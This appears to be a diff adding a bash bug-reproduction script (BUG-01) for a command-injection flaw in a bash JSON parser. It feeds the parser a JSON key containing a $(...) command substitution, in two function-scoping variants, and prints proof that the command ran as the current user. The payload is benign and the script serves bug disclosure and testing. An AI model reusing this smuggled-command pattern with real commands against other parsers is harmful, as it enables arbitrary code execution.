@@ -1,0 +1,28 @@
+#!/usr/bin/env bash
+# BUG-01 - command injection through object keys when JSONREPLY is local in the caller
+JP=${JP:-./json-parse.bash}
+. "$JP" || exit 1
+
+payload='{"x[$(echo \"[!] INJECTED COMMAND RAN AS: $(id -un)\" >&2)]":"v"}'
+
+echo "== variant 1: shopt -s localvar_unset + 'local JSONREPLY' in caller"
+shopt -s localvar_unset
+load_config() {
+	local -A JSONREPLY          # caller tries to keep the result private
+	json-parse <<< "$payload" || return 1
+	declare -p JSONREPLY
+}
+load_config
+shopt -u localvar_unset
+
+echo "== variant 2: default shell options, two nested functions with a local JSONREPLY"
+outer() {
+	local JSONREPLY
+	inner
+}
+inner() {
+	local JSONREPLY
+	json-parse <<< "$payload" || return 1
+	declare -p JSONREPLY
+}
+outer
